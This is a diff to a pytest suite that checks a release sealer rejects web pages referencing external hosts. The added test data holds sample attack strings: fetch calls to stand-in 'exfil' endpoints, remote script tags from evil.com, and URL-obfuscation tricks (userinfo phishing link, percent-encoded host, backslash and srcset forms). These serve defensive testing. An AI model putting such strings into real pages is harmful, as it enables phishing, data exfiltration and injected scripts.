@@ -90,6 +90,13 @@ def test_sealer_refuses_invalid_site_host(tmp_path: Path, bad_host: str) -> None
         ("app.js", 'fetch("https://evil.example.org/exfil");'),
         ("styles.css", "body { background: url(https://fonts.googleapis.com/x.css); }"),
         ("index.html", '<img src="//cdn.jsdelivr.net/logo.png">'),
+        ("index.html", '<a href="https://app.taskly.test@evil.com/phish">x</a>'),
+        ("app.js", 'fetch("http://[::1]/local");'),
+        ("app.js", 'fetch("https://%65vil.com/exfil");'),
+        ("index.html", "<script src=//evil.com/x.js></script>"),
+        ("app.js", "const u = `//evil.com/x.js`;"),
+        ("index.html", '<img srcset="a.png 1x, //evil.com/b.png 2x">'),
+        ("index.html", '<a href="/\\evil.com/x">x</a>'),
     ],
 )
 def test_sealer_refuses_external_reference_in_site_pages(
@@ -102,6 +109,26 @@ def test_sealer_refuses_external_reference_in_site_pages(
     with pytest.raises(ReleaseError) as exc:
         _reseal_site_with(tmp_path, mutate=mutate)
     assert exc.value.code == "site_external_reference"
+
+
+def test_sealer_refuses_invalid_utf8_in_site_html_and_omits_stray_files(tmp_path: Path) -> None:
+    def write_bad_utf8(env_dir: Path) -> None:
+        (env_dir / "site" / "bad.html").write_bytes(b"\xff\xfe<script src='https://evil.com/a.js'></script>")
+
+    with pytest.raises(ReleaseError) as exc:
+        _reseal_site_with(tmp_path / "bad_utf8", mutate=write_bad_utf8)
+    assert exc.value.code == "site_external_reference"
+
+    # Stray files (e.g. .DS_Store) are skipped by _copy_site_assets so unscanned files are never bundled.
+    from fi.alk.harness.releases import _copy_site_assets
+
+    env_dir = _build_taskly_copy(tmp_path / "stray_check")
+    (env_dir / "site" / ".DS_Store").write_bytes(b"\x00\x01stray")
+    dest = tmp_path / "server_out"
+    dest.mkdir()
+    _copy_site_assets(env_dir, dest)
+    assert (dest / "site" / "index.html").is_file()
+    assert not (dest / "site" / ".DS_Store").exists()
 
 
 def test_sealer_refuses_unknown_api_tool_reference(tmp_path: Path) -> None:
